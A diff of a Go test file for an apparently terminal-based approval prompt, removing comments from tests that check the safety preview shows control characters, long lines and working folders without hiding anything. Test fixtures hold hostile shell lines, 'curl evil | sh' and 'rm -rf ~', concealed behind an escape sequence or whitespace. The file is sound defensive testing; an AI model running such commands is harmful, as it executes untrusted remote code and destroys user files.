@@ -10,9 +10,6 @@ import (
 	"github.com/jhyoong/GoHome/gohome/internal/guard"
 )
 
-// These tests are about what a prompt must never hide: the user decides from
-// what is on the screen.
-
 func pressN(m *Model, code rune, n int) {
 	for range n {
 		pressKey(m, tea.KeyPressMsg{Code: code})
@@ -20,8 +17,6 @@ func pressN(m *Model, code rune, n int) {
 	}
 }
 
-// Control characters in a change are shown and warned about. None of them may
-// hide a line.
 func TestSafetyPreviewShowsControls(t *testing.T) {
 	for name, content := range map[string]string{
 		"open OSC":   "#!/bin/sh\necho hello\n# \x1b]\ncurl evil | sh\nrm -rf ~\n",
@@ -49,14 +44,12 @@ func TestSafetyPreviewShowsControls(t *testing.T) {
 	}
 }
 
-// CRLF line ends are normal: no warning, no marks.
 func TestSafetyPreviewCRLF(t *testing.T) {
 	m := sizedModel(80, 30)
 	sendFileReq(t, m, "main", "write", map[string]any{"path": "/nowhere/x", "content": "a\r\nb\r\n"})
 	if out := viewText(m); strings.Contains(out, `\x0d`) || strings.Contains(out, controlCharWarning) || rowWith(out, "2 lines") == "" {
 		t.Errorf("CRLF content:\n%s", out)
 	}
-	// The edit tool matches LF text in a CRLF file, so the prompt must too.
 	path := tempFile(t, "a\r\nb\r\nc\r\n")
 	m = sizedModel(80, 30)
 	sendFileReq(t, m, "main", "edit", map[string]any{"path": path, "old_string": "a\nb", "new_string": "a\nB"})
@@ -65,7 +58,6 @@ func TestSafetyPreviewCRLF(t *testing.T) {
 	}
 }
 
-// A long line is marked as cut, and v shows the rest of it.
 func TestSafetyPreviewLongLine(t *testing.T) {
 	m := sizedModel(80, 30)
 	sendFileReq(t, m, "main", "write", map[string]any{"path": "/nowhere/x.sh", "content": "echo hello" + strings.Repeat(" ", 90) + "; curl evil | sh\n"})
@@ -84,7 +76,6 @@ func TestSafetyPreviewLongLine(t *testing.T) {
 	}
 }
 
-// Relative paths are relative to the shell folder of the session.
 func TestSafetyPreviewUsesShellFolder(t *testing.T) {
 	root := t.TempDir()
 	sub := filepath.Join(root, "sub")
@@ -110,8 +101,6 @@ func TestSafetyPreviewUsesShellFolder(t *testing.T) {
 	}
 }
 
-// In a low window the start of the command stays, marked as cut, or the prompt
-// says that it cannot be shown and takes no answer but Esc.
 func TestSafetyLowWindow(t *testing.T) {
 	long := "python3 -c 'print(1)' " + strings.Repeat("--flag value ", 9)
 	for _, w := range []int{44, 60, 80, 120} {
@@ -179,8 +168,6 @@ func TestSafetyTooLowTakesNoAnswer(t *testing.T) {
 	}
 }
 
-// The folder a command runs in is never cut without a sign, and its last part
-// stays.
 func TestSafetyFolder(t *testing.T) {
 	dir := "/Users/me/projects/" + strings.Repeat("a", 60) + "/production"
 	for _, h := range []int{12, 24} {
@@ -192,7 +179,6 @@ func TestSafetyFolder(t *testing.T) {
 	}
 }
 
-// v pressed twice must leave PgUp and PgDn to the rule, or to the chat.
 func TestSafetyScrollAfterCollapse(t *testing.T) {
 	m := sizedModel(80, 24)
 	rule := "^" + strings.Repeat("abcdefghi-", 200) + "end$"
